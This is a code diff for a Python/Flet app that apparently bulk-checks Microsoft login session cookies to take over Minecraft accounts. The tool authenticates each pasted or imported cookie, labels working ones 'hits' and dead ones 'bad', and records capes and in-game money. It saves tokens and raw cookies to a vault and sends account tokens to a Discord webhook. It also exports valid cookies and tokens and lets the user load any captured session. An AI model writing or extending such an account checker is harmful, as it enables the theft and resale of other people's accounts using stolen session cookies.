+                            f"{cookie_multi_state['success']} hits • {cookie_multi_state['failed']} bad • "
+                            f"{cpm} CPM • ETA {eta_txt}"
+                        )
+                        if (now_ts - last_ui_ts[0]) >= 0.18 or cookie_multi_state["processed"] == len(work_items):
+                            last_ui_ts[0] = now_ts
+                            should_render = True
+                    if should_render:
+                        render_active_screen()
+
+                def _check_one(idx, entry_obj):
+                    while cookie_multi_state["paused"] and not cookie_multi_state["cancel"]:
+                        time.sleep(0.2)
+                    if cookie_multi_state["cancel"]:
+                        return None
+                    lbl = entry_obj.get("label") or f"Cookie #{idx}"
+                    raw_c = entry_obj.get("raw_cookie") or ""
+                    try:
+                        res = authenticate_mc_cookie(raw_c)
+                    except LoginError as err:
+                        item = {
+                            "ok": False,
+                            "token": "",
+                            "raw_cookie": raw_c,
+                            "label": lbl,
+                            "name": lbl,
+                            "email": entry_obj.get("email") or "—",
+                            "uuid": "—",
+                            "ownership": "—",
+                            "capes": [],
+                            "money": "—",
+                            "detail": str(err),
+                        }
+                        _record(item)
+                        return item
+                    except Exception as err:
+                        item = {
+                            "ok": False,
+                            "token": "",
+                            "raw_cookie": raw_c,
+                            "label": lbl,
+                            "name": lbl,
+                            "email": entry_obj.get("email") or "—",
+                            "uuid": "—",
+                            "ownership": "—",
+                            "capes": [],
+                            "money": "—",
+                            "detail": f"Error: {scrub_secrets(str(err), [raw_c])}",
+                        }
+                        _record(item)
+                        return item
+
+                    mc_tok = res["token"]
+                    name = res["name"]
+                    uuid_str = res["uuid"]
+                    capes = res["capes"]
+
+                    if fast_mode:
+                        donut_info = {"available": False, "money_fmt": "Skipped (Fast)", "shards_fmt": "—"}
+                    else:
+                        try:
+                            donut_info = fetch_donut_stats(name, donut_pool)
+                        except Exception:
+                            donut_info = {"available": False, "money_fmt": "Unavailable", "shards_fmt": "—"}
+
+                    saved_rec = {
+                        "name": name,
+                        "uuid": uuid_str,
+                        "email": res["email"],
+                        "ownership": res["ownership"],
+                        "token": mc_tok,
+                        "raw_cookie": raw_c,
+                        "capes": capes,
+                        "donut_money": donut_info.get("money_fmt", "Unavailable"),
+                        "donut_shards": donut_info.get("shards_fmt", "—"),
+                        "hypixel_tag": "IDLE",
+                        "hypixel_detail": "Not checked yet.",
+                        "donut_tag": "IDLE",
+                        "donut_detail": "Not checked yet.",
+                        "saved_at": time.strftime("%d %b • %I:%M %p"),
+                    }
+                    with lock:
+                        upsert_saved_cookie(saved_rec)
+
+                    if app_settings["webhook_enabled"] and webhook_cfg["url"] and app_settings["multi_send_each"]:
+                        try:
+                            send_discord_cv2_webhook(
+                                webhook_cfg["url"],
+                                category=f"Bulk Cookie ({idx}/{len(work_items)})",
+                                display_name=name,
+                                account_id=uuid_str,
+                                token=mc_tok,
+                                account_status=f"Valid Cookie ({res['ownership']})",
+                                capes=capes,
+                                donut_stats=donut_info,
+                                emojis=cv2_emojis,
+                                attach_token_file=app_settings["attach_token_file"],
+                            )
+                        except Exception:
+                            pass
+
+                    item = {
+                        "ok": True,
+                        "token": mc_tok,
+                        "raw_cookie": raw_c,
+                        "label": lbl,
+                        "name": name,
+                        "email": res["email"],
+                        "uuid": uuid_str,
+                        "ownership": res["ownership"],
+                        "capes": capes,
+                        "money": donut_info.get("money_fmt", "Unavailable"),
+                        "detail": f"{res['ownership']} • {len(capes)} cape(s) • Donut: {donut_info.get('money_fmt', 'Unavailable')}",
+                    }
+                    _record(item)
+                    return item
+
+                with ThreadPoolExecutor(max_workers=workers) as pool:
+                    futures = []
+                    for idx, entry_obj in enumerate(work_items, 1):
+                        while cookie_multi_state["paused"] and not cookie_multi_state["cancel"]:
+                            time.sleep(0.2)
+                        if cookie_multi_state["cancel"]:
+                            break
+                        futures.append(pool.submit(_check_one, idx, entry_obj))
+                    for fut in as_completed(futures):
+                        try:
+                            fut.result()
+                        except Exception:
+                            pass
+
+                clean_hits = build_clean_hits_export(cookie_multi_state["all_results"])
+                if clean_hits.strip():
+                    saved_auto, _ = save_text_to_local_fallback("autosave_cookie_hits.txt", clean_hits)
+                    if saved_auto:
+                        cookie_multi_state["last_autosave"] = saved_auto
+
+                if cookie_multi_state["cancel"]:
+                    cookie_multi_state["status_msg"] = (
+                        f"Stopped at {cookie_multi_state['processed']}/{cookie_multi_state['total']} • "
+                        f"{cookie_multi_state['success']} hits • {cookie_multi_state['failed']} bad."
+                    )
+                    toast(f"Bulk cookie stopped: {cookie_multi_state['success']} hits.", "#D97706")
+                else:
+                    cookie_multi_state["status_msg"] = (
+                        f"Completed: {cookie_multi_state['success']} valid cookies, {cookie_multi_state['failed']} failed."
+                    )
+                    toast(f"Bulk cookies done: {cookie_multi_state['success']}/{cookie_multi_state['total']} hits!", "#059669")
+
+                if app_settings["webhook_enabled"] and webhook_cfg["url"]:
+                    try:
+                        send_discord_cv2_webhook(
+                            webhook_cfg["url"],
+                            category="Bulk Cookie Check",
+                            account_status="Batch Completed",
+                            batch_stats={
+                                "processed": cookie_multi_state["processed"],
+                                "success": cookie_multi_state["success"],
+                                "failed": cookie_multi_state["failed"],
+                            },
+                            emojis=cv2_emojis,
+                            attach_token_file=False,
+                        )
+                    except Exception:
+                        pass
+            finally:
+                cookie_multi_state["active"] = False
+                cookie_multi_state["paused"] = False
+                cookie_multi_state["cancel"] = False
+                render_active_screen()
+
+        threading.Thread(target=_worker, daemon=True).start()
+
+    def cancel_bulk_cookie_check(e=None):
+        if cookie_multi_state["active"]:
+            cookie_multi_state["cancel"] = True
+            cookie_multi_state["paused"] = False
+            cookie_multi_state["status_msg"] = "Stopping bulk cookie check..."
+            render_active_screen()
+
     def build_single_screen():
         th = T()
         logged = bool(session["token"] and session["name"])
@@ -3616,6 +4533,813 @@ def main(page: ft.Page):
             scroll=ft.ScrollMode.AUTO,
         )
 
+    # ===================== COOKIE CHECKER SCREENS =====================
+    def build_cookie_single_screen():
+        th = T()
+        logged = bool(cookie_session["token"] and cookie_session["name"])
+        raw_uuid = (cookie_session["uuid"] or "").replace("-", "")
+        avatar_url = f"https://mc-heads.net/avatar/{raw_uuid}/128" if raw_uuid else None
+        capes = cookie_session["capes"]
+        donut = cookie_session["donut"]
+        _, parsed_meta = parse_netscape_cookies(cookie_session["raw_cookie"])
+
+        hero_card = glass_card(
+            ft.Column(
+                [
+                    ft.Row(
+                        [
+                            ft.Container(
+                                width=60,
+                                height=60,
+                                border_radius=16,
+                                bgcolor="#33FFFFFF",
+                                border=ft.border.all(1.5, "#66FFFFFF"),
+                                alignment=ft.alignment.center,
+                                content=(
+                                    ft.Image(src=avatar_url, width=56, height=56, border_radius=14, fit=ft.ImageFit.COVER)
+                                    if avatar_url
+                                    else ft.Icon(ICONS.KEY, color="#FFFFFF", size=30)
+                                ),
+                            ),
+                            ft.Column(
+                                [
+                                    ft.Text(cookie_session["name"] or "MC Cookie Checker", size=18, weight=ft.FontWeight.BOLD, color="#FFFFFF"),
+                                    ft.Text(
+                                        cookie_session["email"] if logged else (parsed_meta["email"] or "Paste Netscape cookie or import .txt"),
+                                        size=11,
+                                        color="#E0E7FF",
+                                        selectable=True,
+                                    ),
+                                    ft.Text(
+                                        cookie_session["uuid"] if logged else f"Detected cookies: {parsed_meta['count']} • Auth: {'Yes' if parsed_meta['has_auth'] else 'No'}",
+                                        size=10,
+                                        color="#C7D2FE",
+                                        selectable=logged,
+                                    ),
+                                ],
+                                spacing=2,
+                                expand=True,
+                            ),
+                        ],
+                        spacing=12,
+                    ),
+                    ft.Row(
+                        [
+                            ft.Container(
+                                expand=True,
+                                bgcolor="#24FFFFFF",
+                                border_radius=12,
+                                padding=10,
+                                content=ft.Column(
+                                    [
+                                        ft.Text("COOKIE STATUS", size=9, color="#E0E7FF", weight=ft.FontWeight.BOLD),
+                                        ft.Text(cookie_session["status"], size=13, color="#FFFFFF", weight=ft.FontWeight.BOLD),
+                                    ],
+                                    spacing=2,
+                                ),
+                            ),
+                            ft.Container(
+                                expand=True,
+                                bgcolor="#24FFFFFF",
+                                border_radius=12,
+                                padding=10,
+                                content=ft.Column(
+                                    [
+                                        ft.Text("DONUT MONEY", size=9, color="#E0E7FF", weight=ft.FontWeight.BOLD),
+                                        ft.Text(donut["money_fmt"] if logged else "—", size=13, color="#FFFFFF", weight=ft.FontWeight.BOLD),
+                                    ],
+                                    spacing=2,
+                                ),
+                            ),
+                        ],
+                        spacing=8,
+                    ),
+                ],
+                spacing=12,
+            ),
+            gradient=ft.LinearGradient(
+                begin=ft.alignment.top_left,
+                end=ft.alignment.bottom_right,
+                colors=["#0F766E", "#0284C7", "#4F46E5"] if logged else ["#312E81", "#4F46E5", "#0891B2"],
+            ),
+            border_color="#44FFFFFF",
+        )
+
+        ck_input = glass_input(
+            "Microsoft Netscape Cookies (.microsoft.com / .login.live.com / .live.com)",
+            value=cookie_session["raw_cookie"],
+            hint="Paste tab-separated Netscape cookie lines or tap Import Cookie .txt...",
+            multiline=True,
+            min_lines=5,
+            max_lines=8,
+            on_change=lambda e: cookie_session.__setitem__("raw_cookie", e.control.value or ""),
+        )
+
+        feedback = ft.Container(visible=False)
+        if cookie_session["msg"]:
+            c = "#10B981" if cookie_session["ok"] is True else ("#EF4444" if cookie_session["ok"] is False else "#06B6D4")
+            feedback = ft.Container(
+                bgcolor=f"#1A{c[1:]}",
+                border_radius=12,
+                padding=10,
+                border=ft.border.all(1, c),
+                content=ft.Text(cookie_session["msg"], size=12, color=th["text_primary"]),
+            )
+
+        cape_pills = (
+            [badge_pill(c, "UNBANNED") for c in capes]
+            if capes
+            else [ft.Text("No capes detected" if logged else "Check a cookie to inspect capes & MC token", size=12, color=th["text_muted"])]
+        )
+
+        return ft.Column(
+            [
+                section_label("COOKIE MODE • SINGLE COOKIE CHECK"),
+                hero_card,
+                glass_card(
+                    ft.Column(
+                        [
+                            ft.Row(
+                                [
+                                    ft.ElevatedButton(
+                                        "Import Cookie .txt",
+                                        icon=ICONS.UPLOAD_FILE,
+                                        bgcolor=th["accent_soft"],
+                                        color=th["accent"],
+                                        expand=True,
+                                        on_click=lambda _: single_cookie_picker.pick_files(
+                                            dialog_title="Select Netscape Cookie .txt",
+                                            allow_multiple=False,
+                                            allowed_extensions=["txt"],
+                                        ),
+                                    ),
+                                    ft.ElevatedButton(
+                                        "Clear",
+                                        icon=ICONS.CLEAR_ALL,
+                                        bgcolor="#1FEF4444",
+                                        color="#EF4444",
+                                        on_click=lambda _: (
+                                            cookie_session.update({
+                                                "raw_cookie": "",
+                                                "token": None,
+                                                "name": None,
+                                                "uuid": None,
+                                                "email": "—",
+                                                "ownership": "—",
+                                                "capes": [],
+                                                "status": "No Cookie Loaded",
+                                                "msg": "",
+                                                "ok": None,
+                                            }),
+                                            render_shell_header(),
+                                            render_active_screen(),
+                                        ),
+                                    ),
+                                ],
+                                spacing=8,
+                            ),
+                            ck_input,
+                            ft.Row(
+                                [
+                                    ft.Container(
+                                        expand=True,
+                                        content=gradient_btn(
+                                            "Check Cookie" if not cookie_session["busy"] else "Checking...",
+                                            ICONS.BOLT,
+                                            ["#0D9488", "#0284C7"],
+                                            lambda _: run_single_cookie_check(full_pipeline=False),
+                                            loading=cookie_session["busy"],
+                                        ),
+                                    ),
+                                    ft.Container(
+                                        expand=True,
+                                        content=gradient_btn(
+                                            "Full + Bans",
+                                            ICONS.SHIELD,
+                                            ["#4F46E5", "#7C3AED"],
+                                            lambda _: run_single_cookie_check(full_pipeline=True),
+                                            loading=cookie_session["busy"],
+                                        ),
+                                    ),
+                                ],
+                                spacing=8,
+                            ),
+                            feedback,
+                        ],
+                        spacing=10,
+                    )
+                ),
+                glass_card(
+                    ft.Column(
+                        [
+                            ft.Row(
+                                [
+                                    ft.Text(f"Account & Capes ({len(capes)})", size=14, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
+                                    badge_pill(cookie_session["ownership"] if logged else "IDLE", "UNBANNED" if logged else "IDLE"),
+                                ],
+                                alignment=ft.MainAxisAlignment.SPACE_BETWEEN,
+                            ),
+                            ft.Row(cape_pills, wrap=True, spacing=6, run_spacing=6),
+                            ft.Divider(height=1, color=th["divider"]),
+                            ft.Row(
+                                [
+                                    ft.ElevatedButton(
+                                        "Copy MC Token",
+                                        icon=ICONS.COPY,
+                                        bgcolor="#10B981",
+                                        color="#FFFFFF",
+                                        expand=True,
+                                        disabled=not logged,
+                                        on_click=lambda _: copy_text(cookie_session["token"], "MC Token", sensitive=True),
+                                    ),
+                                    ft.ElevatedButton(
+                                        "Save Vault",
+                                        icon=ICONS.BOOKMARK,
+                                        bgcolor=th["accent_soft"],
+                                        color=th["accent"],
+                                        expand=True,
+                                        disabled=not logged,
+                                        on_click=lambda _: save_current_cookie_to_vault(silent=False),
+                                    ),
+                                ],
+                                spacing=8,
+                            ),
+                            ft.Row(
+                                [
+                                    ft.ElevatedButton(
+                                        "Export capes.txt",
+                                        icon=ICONS.DOWNLOAD,
+                                        bgcolor=th["surface_subtle"],
+                                        color=th["text_primary"],
+                                        expand=True,
+                                        disabled=not capes,
+                                        on_click=lambda _: export_capes_txt(capes),
+                                    ),
+                                    ft.ElevatedButton(
+                                        "Ban Check →",
+                                        icon=ICONS.SHIELD,
+                                        bgcolor=th["surface_subtle"],
+                                        color=th["text_primary"],
+                                        expand=True,
+                                        disabled=not logged,
+                                        on_click=lambda _: switch_tab(2),
+                                    ),
+                                ],
+                                spacing=8,
+                            ),
+                        ],
+                        spacing=10,
+                    )
+                ),
+            ],
+            spacing=12,
+            scroll=ft.ScrollMode.AUTO,
+        )
+
+    def build_cookie_bulk_screen():
+        th = T()
+        prog_val = (cookie_multi_state["processed"] / cookie_multi_state["total"]) if cookie_multi_state["total"] > 0 else 0.0
+
+        def _toggle_pause(e=None):
+            if not cookie_multi_state["active"]:
+                return
+            cookie_multi_state["paused"] = not cookie_multi_state["paused"]
+            toast("Bulk cookie check paused." if cookie_multi_state["paused"] else "Resumed.", "#0D9488")
+            render_active_screen()
+
+        def _export_hits_tokens(e=None):
+            hits_txt = build_clean_hits_export(cookie_multi_state.get("all_results") or cookie_multi_state.get("results"))
+            if not hits_txt.strip():
+                toast("No valid cookie hits to export yet.", "#D97706")
+                return
+            cnt = len([ln for ln in hits_txt.splitlines() if ln.strip()])
+            trigger_text_export(hits_txt, f"{cnt} MC tokens (1/line)", "cookie_hits.txt", copy_to_clip=True)
+
+        def _copy_hits_tokens(e=None):
+            hits_txt = build_clean_hits_export(cookie_multi_state.get("all_results") or cookie_multi_state.get("results"))
+            if not hits_txt.strip():
+                toast("No valid cookie hits to copy yet.", "#D97706")
+                return
+            cnt = len([ln for ln in hits_txt.splitlines() if ln.strip()])
+            copy_text(hits_txt, f"{cnt} MC tokens (1/line)", sensitive=True)
+
+        def _export_cookies_zip(e=None):
+            out_path, err = export_valid_cookies_zip(cookie_multi_state.get("all_results") or cookie_multi_state.get("results"))
+            if out_path:
+                toast(f"Exported valid cookies ZIP → {out_path}", "#059669")
+            else:
+                toast(err or "No valid cookies to export.", "#D97706")
+
+        def _export_full_rep(e=None):
+            rep = build_bulk_full_report(cookie_multi_state.get("all_results") or cookie_multi_state.get("results"))
+            if not rep.strip():
+                toast("No valid hits for report yet.", "#D97706")
+                return
+            trigger_text_export(rep, "cookie report", "cookie_report.txt", copy_to_clip=True)
+
+        def _retry_failed(e=None):
+            if cookie_multi_state["active"]:
+                toast("Stop the current bulk check first.", "#D97706")
+                return
+            failed_q = []
+            for r in cookie_multi_state.get("all_results", []):
+                if not r.get("ok") and r.get("raw_cookie"):
+                    failed_q.append({
+                        "label": r.get("label") or r.get("name") or "Cookie",
+                        "raw_cookie": r["raw_cookie"],
+                        "email": r.get("email", ""),
+                        "cookie_count": 0,
+                    })
+            if not failed_q:
+                toast("No failed cookies to retry.", "#D97706")
+                return
+            cookie_multi_state["queue"] = failed_q
+            cookie_multi_state["raw_input"] = ""
+            cookie_multi_state["total"] = len(failed_q)
+            cookie_multi_state["file_label"] = f"Retry queue loaded • {len(failed_q)} failed cookie(s)"
+            render_active_screen()
+            toast(f"Loaded {len(failed_q)} failed cookies into queue!", "#0D9488")
+
+        def _load_into_single_cookie(item):
+            cookie_session.update({
+                "raw_cookie": item.get("raw_cookie", ""),
+                "token": item.get("token") or None,
+                "name": item.get("name") if item.get("ok") else None,
+                "uuid": item.get("uuid") if item.get("ok") else None,
+                "email": item.get("email", "—"),
+                "ownership": item.get("ownership", "—"),
+                "capes": list(item.get("capes") or []),
+                "donut": {
+                    "available": item.get("money") not in (None, "—", "Unavailable", "Skipped (Fast)"),
+                    "money_fmt": item.get("money", "Unavailable"),
+                    "shards_fmt": "—",
+                },
+                "status": f"Valid ({item.get('ownership', 'OK')})" if item.get("ok") else "Loaded",
+                "ok": item.get("ok"),
+                "msg": f"Loaded {item.get('name')} from Bulk Cookie Check.",
+            })
+            if item.get("ok") and item.get("token"):
+                session.update({
+                    "token": item["token"],
+                    "name": item["name"],
+                    "uuid": item["uuid"],
+                    "capes": list(item.get("capes") or []),
+                    "donut": cookie_session["donut"],
+                    "status": "Authorized (Cookie)",
+                })
+            switch_tab(0)
+            toast(f"Loaded {item.get('name', 'cookie')} into Single Cookie!", "#0D9488")
+
+        ck_paste = glass_input(
+            "Paste Netscape Cookies (Separate multiple cookies with ===)",
+            value=cookie_multi_state["raw_input"],
+            hint="Or tap Import .txt / .zip above to load multiple cookie files...",
+            multiline=True,
+            min_lines=3,
+            max_lines=6,
+            on_change=lambda e: cookie_multi_state.__setitem__("raw_input", e.control.value or ""),
+        )
+
+        all_items = list(reversed(cookie_multi_state.get("all_results") or cookie_multi_state.get("results") or []))
+        fmode = cookie_multi_state.get("filter_mode", "all")
+        q = (cookie_multi_state.get("search_query") or "").strip().lower()
+
+        hits_cnt = sum(1 for r in all_items if r.get("ok"))
+        capes_cnt = sum(1 for r in all_items if r.get("ok") and len(r.get("capes") or []) > 0)
+        fail_cnt = sum(1 for r in all_items if not r.get("ok"))
+
+        filtered = []
+        for r in all_items:
+            if fmode == "hits" and not r.get("ok"):
+                continue
+            if fmode == "capes" and not (r.get("ok") and len(r.get("capes") or []) > 0):
+                continue
+            if fmode == "failed" and r.get("ok"):
+                continue
+            if q:
+                hay = f"{r.get('name','')} {r.get('email','')} {r.get('uuid','')} {r.get('detail','')}".lower()
+                if q not in hay:
+                    continue
+            filtered.append(r)
+
+        def _chip(lbl, key):
+            active = fmode == key
+            return ft.Container(
+                padding=ft.padding.symmetric(horizontal=10, vertical=6),
+                border_radius=999,
+                bgcolor=th["accent"] if active else th["surface_subtle"],
+                border=ft.border.all(1, th["accent"] if active else th["card_border"]),
+                on_click=lambda _, m=key: (cookie_multi_state.__setitem__("filter_mode", m), render_active_screen()),
+                content=ft.Text(lbl, size=10, weight=ft.FontWeight.BOLD, color="#FFFFFF" if active else th["text_secondary"]),
+            )
+
+        cards = []
+        if not all_items:
+            cards.append(
+                glass_card(
+                    ft.Column(
+                        [
+                            ft.Icon(ICONS.LAYERS_OUTLINED, size=32, color=th["text_muted"]),
+                            ft.Text("No Bulk Cookie Results Yet", size=13, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
+                            ft.Text("Import .txt cookie files, a .zip of cookies, or paste above, then tap Start Bulk Cookies.", size=11, color=th["text_muted"], text_align=ft.TextAlign.CENTER),
+                        ],
+                        horizontal_alignment=ft.CrossAxisAlignment.CENTER,
+                        spacing=6,
+                    ),
+                    padding=18,
+                )
+            )
+        elif not filtered:
+            cards.append(glass_card(ft.Text("No results match the current filter/search.", size=12, color=th["text_muted"], text_align=ft.TextAlign.CENTER), padding=16))
+        else:
+            for item in filtered[:150]:
+                ok = item["ok"]
+                tok_val = item.get("token", "")
+                cards.append(
+                    glass_card(
+                        ft.Row(
+                            [
+                                ft.Icon(ICONS.CHECK_CIRCLE if ok else ICONS.CANCEL, color="#10B981" if ok else "#EF4444", size=20),
+                                ft.Column(
+                                    [
+                                        ft.Text(item["name"], size=13, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
+                                        ft.Text(f"{item.get('email', '—')} • {item['detail']}", size=11, color=th["text_secondary"]),
+                                    ],
+                                    spacing=1,
+                                    expand=True,
+                                ),
+                                ft.Column(
+                                    [
+                                        badge_pill("HIT" if ok else "DEAD", "UNBANNED" if ok else "BANNED"),
+                                        ft.Row(
+                                            [
+                                                ft.IconButton(
+                                                    icon=ICONS.COPY,
+                                                    icon_size=16,
+                                                    icon_color=th["accent"],
+                                                    tooltip="Copy MC Token",
+                                                    disabled=not tok_val,
+                                                    on_click=lambda _, t=tok_val: copy_text(t, "MC Token", sensitive=True),
+                                                    style=ft.ButtonStyle(padding=4),
+                                                ),
+                                                ft.IconButton(
+                                                    icon=ICONS.LOGIN,
+                                                    icon_size=16,
+                                                    icon_color="#10B981" if ok else th["text_muted"],
+                                                    tooltip="Load in Single Cookie",
+                                                    on_click=lambda _, it=item: _load_into_single_cookie(it),
+                                                    style=ft.ButtonStyle(padding=4),
+                                                ),
+                                            ],
+                                            spacing=0,
+                                        ),
+                                    ],
+                                    horizontal_alignment=ft.CrossAxisAlignment.END,
+                                    spacing=2,
+                                ),
+                            ],
+                            spacing=10,
+                        ),
+                        padding=12,
+                    )
+                )
+
+        pause_icon = ICONS.PLAY_ARROW if cookie_multi_state["paused"] else getattr(ICONS, "PAUSE", ICONS.HOURGLASS_TOP)
+        autosave_note = (
+            ft.Text(f"Auto-saved MC tokens: {cookie_multi_state['last_autosave']}", size=10, color="#10B981")
+            if cookie_multi_state.get("last_autosave")
+            else ft.Container()
+        )
+
+        return ft.Column(
+            [
+                section_label("COOKIE MODE • BULK COOKIE CHECK"),
+                glass_card(
+                    ft.Column(
+                        [
+                            ft.Row(
+                                [
+                                    ft.ElevatedButton(
+                                        "Import .txt / .zip",
+                                        icon=ICONS.UPLOAD_FILE,
+                                        bgcolor=th["accent_soft"],
+                                        color=th["accent"],
+                                        expand=True,
+                                        on_click=lambda _: bulk_cookie_picker.pick_files(
+                                            dialog_title="Select Cookie .txt or .zip Files",
+                                            allow_multiple=True,
+                                            allowed_extensions=["txt", "zip"],
+                                        ),
+                                    ),
+                                    ft.ElevatedButton(
+                                        "Clear",
+                                        icon=ICONS.CLEAR_ALL,
+                                        bgcolor="#1FEF4444",
+                                        color="#EF4444",
+                                        on_click=lambda _: (
+                                            cookie_multi_state.update({
+                                                "queue": [],
+                                                "raw_input": "",
+                                                "results": [],
+                                                "all_results": [],
+                                                "processed": 0,
+                                                "total": 0,
+                                                "success": 0,
+                                                "failed": 0,
+                                                "filter_mode": "all",
+                                                "search_query": "",
+                                                "last_autosave": "",
+                                                "file_label": "Queue cleared.",
+                                                "status_msg": "Ready for bulk MC cookie check.",
+                                            }),
+                                            render_active_screen(),
+                                        ),
+                                    ),
+                                ],
+                                spacing=8,
+                            ),
+                            ft.Text(cookie_multi_state["file_label"], size=11, color=th["text_muted"]),
+                            ck_paste,
+                            ft.Row(
+                                [
+                                    ft.ElevatedButton("Export Hits", icon=ICONS.DOWNLOAD, bgcolor="#10B981", color="#FFFFFF", expand=True, on_click=_export_hits_tokens),
+                                    ft.ElevatedButton("Copy Hits", icon=ICONS.CONTENT_COPY, bgcolor=th["accent_soft"], color=th["accent"], expand=True, on_click=_copy_hits_tokens),
+                                ],
+                                spacing=8,
+                            ),
+                            ft.Row(
+                                [
+                                    ft.ElevatedButton("Export .zip", icon=ICONS.SAVE, bgcolor=th["surface_subtle"], color=th["text_primary"], expand=True, on_click=_export_cookies_zip),
+                                    ft.ElevatedButton("Report", icon=ICONS.BADGE, bgcolor=th["surface_subtle"], color=th["text_primary"], expand=True, on_click=_export_full_rep),
+                                    ft.ElevatedButton("Retry Bad", icon=ICONS.REFRESH, bgcolor=th["surface_subtle"], color=th["text_primary"], expand=True, on_click=_retry_failed),
+                                ],
+                                spacing=6,
+                            ),
+                            ft.Row(
+                                [
+                                    stat_tile("PROCESSED", f"{cookie_multi_state['processed']}/{cookie_multi_state['total']}"),
+                                    stat_tile("HITS", str(cookie_multi_state["success"]), "#10B981"),
+                                    stat_tile("DEAD", str(cookie_multi_state["failed"]), "#EF4444"),
+                                ],
+                                spacing=8,
+                            ),
+                            ft.ProgressBar(
+                                value=prog_val if cookie_multi_state["total"] > 0 else None,
+                                color=th["accent"],
+                                bgcolor=th["surface_subtle"],
+                                visible=cookie_multi_state["active"] or cookie_multi_state["processed"] > 0,
+                                border_radius=8,
+                            ),
+                            ft.Text(cookie_multi_state["status_msg"], size=12, color=th["text_secondary"], weight=ft.FontWeight.W_600),
+                            autosave_note,
+                            ft.Row(
+                                [
+                                    ft.Container(
+                                        expand=True,
+                                        content=gradient_btn(
+                                            "Start Bulk Cookies" if not cookie_multi_state["active"] else ("Paused..." if cookie_multi_state["paused"] else "Checking..."),
+                                            ICONS.PLAY_ARROW,
+                                            ["#0D9488", "#0284C7"],
+                                            run_bulk_cookie_check,
+                                            loading=cookie_multi_state["active"] and not cookie_multi_state["paused"],
+                                        ),
+                                    ),
+                                    ft.ElevatedButton(
+                                        "Resume" if cookie_multi_state["paused"] else "Pause",
+                                        icon=pause_icon,
+                                        bgcolor=th["accent_soft"],
+                                        color=th["accent"],
+                                        height=46,
+                                        disabled=not cookie_multi_state["active"],
+                                        on_click=_toggle_pause,
+                                    ),
+                                    ft.ElevatedButton(
+                                        "Stop",
+                                        icon=ICONS.STOP,
+                                        bgcolor="#1FEF4444",
+                                        color="#EF4444",
+                                        height=46,
+                                        disabled=not cookie_multi_state["active"],
+                                        on_click=cancel_bulk_cookie_check,
+                                    ),
+                                ],
+                                spacing=6,
+                            ),
+                        ],
+                        spacing=10,
+                    )
+                ),
+                section_label("COOKIE RESULTS"),
+                glass_card(
+                    ft.Column(
+                        [
+                            ft.Row(
+                                [
+                                    _chip(f"All ({len(all_items)})", "all"),
+                                    _chip(f"Hits ({hits_cnt})", "hits"),
+                                    _chip(f"Capes ({capes_cnt})", "capes"),
+                                    _chip(f"Dead ({fail_cnt})", "failed"),
+                                ],
+                                wrap=True,
+                                spacing=6,
+                                run_spacing=6,
+                            ),
+                            glass_input(
+                                "Search Cookie Results",
+                                value=cookie_multi_state["search_query"],
+                                hint="Filter by MC name, email, or UUID...",
+                                prefix_icon=ICONS.SEARCH,
+                                on_change=lambda e: (cookie_multi_state.__setitem__("search_query", e.control.value or ""), render_active_screen()),
+                            ),
+                        ],
+                        spacing=8,
+                    ),
+                    padding=12,
+                ),
+                *cards,
+            ],
+            spacing=12,
+            scroll=ft.ScrollMode.AUTO,
+        )
+
+    def build_cookie_saved_screen():
+        th = T()
+        cat = cookie_vault_state["category"]
+        q = cookie_vault_state["query"].lower()
+
+        def seg_btn(label, key):
+            active = cat == key
+            ctrl = ft.Container(
+                expand=True,
+                alignment=ft.alignment.center,
+                padding=ft.padding.symmetric(vertical=10),
+                border_radius=12,
+                bgcolor=th["accent"] if active else "transparent",
+                ink=True,
+                content=ft.Text(label, size=12, weight=ft.FontWeight.BOLD, color="#FFFFFF" if active else th["text_secondary"]),
+            )
+            ctrl.on_click = lambda _: (cookie_vault_state.__setitem__("category", key), render_active_screen())
+            return ctrl
+
+        filtered = []
+        for idx, item in enumerate(saved_cookies):
+            uname = (item.get("name") or "").lower()
+            em = (item.get("email") or "").lower()
+            uid = (item.get("uuid") or "").lower()
+            ht = item.get("hypixel_tag", "IDLE")
+            dt = item.get("donut_tag", "IDLE")
+            if q and (q not in uname and q not in em and q not in uid):
+                continue
+            if cat == "BANNED" and not (ht in ("BANNED", "BLOCKED") or dt in ("BANNED", "BLOCKED")):
+                continue
+            if cat == "UNBANNED" and not (ht == "UNBANNED" or dt == "UNBANNED"):
+                continue
+            filtered.append((idx, item))
+
+        cards_col = []
+        if not filtered:
+            cards_col.append(
+                glass_card(
+                    ft.Column(
+                        [
+                            ft.Icon(ICONS.BOOKMARK_BORDER, size=30, color=th["accent"]),
+                            ft.Text(f"No {cat.title()} Saved Cookies", size=14, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
+                            ft.Text("Valid cookies checked in Single or Bulk Cookie mode are saved here automatically.", size=11, color=th["text_muted"], text_align=ft.TextAlign.CENTER),
+                        ],
+                        horizontal_alignment=ft.CrossAxisAlignment.CENTER,
+                        spacing=6,
+                    ),
+                    padding=20,
+                )
+            )
+        else:
+            for real_idx, item in filtered:
+                uname = item.get("name", "Unknown")
+                uid = item.get("uuid", "—")
+                raw_uid = uid.replace("-", "")
+                em = item.get("email", "—")
+                own = item.get("ownership", "Verified")
+                capes = item.get("capes", []) or []
+                money = item.get("donut_money", "Unavailable")
+
+                def _mk_load(en):
+                    def _fn(e):
+                        cookie_session.update({
+                            "raw_cookie": en.get("raw_cookie", ""),
+                            "token": en.get("token"),
+                            "name": en.get("name"),
+                            "uuid": en.get("uuid"),
+                            "email": en.get("email", "—"),
+                            "ownership": en.get("ownership", "Verified"),
+                            "capes": list(en.get("capes") or []),
+                            "donut": {"available": en.get("donut_money", "Unavailable") != "Unavailable", "money_fmt": en.get("donut_money", "Unavailable"), "shards_fmt": en.get("donut_shards", "—")},
+                            "status": f"Valid ({en.get('ownership', 'OK')})",
+                            "ok": True,
+                            "msg": f"Loaded {en.get('name')} from Cookie Vault.",
+                        })
+                        session.update({
+                            "token": en.get("token"),
+                            "name": en.get("name"),
+                            "uuid": en.get("uuid"),
+                            "capes": list(en.get("capes") or []),
+                            "donut": cookie_session["donut"],
+                            "status": "Authorized (Cookie)",
+                        })
+                        switch_tab(0)
+                        toast(f"Loaded {en.get('name')}!", "#0D9488")
+                    return _fn
+
+                def _mk_del(ridx, nm):
+                    def _fn(e):
+                        if 0 <= ridx < len(saved_cookies):
+                            saved_cookies.pop(ridx)
+                            persist_saved_cookies()
+                            render_active_screen()
+                            toast(f"Removed {nm} from Cookie Vault.")
+                    return _fn
+
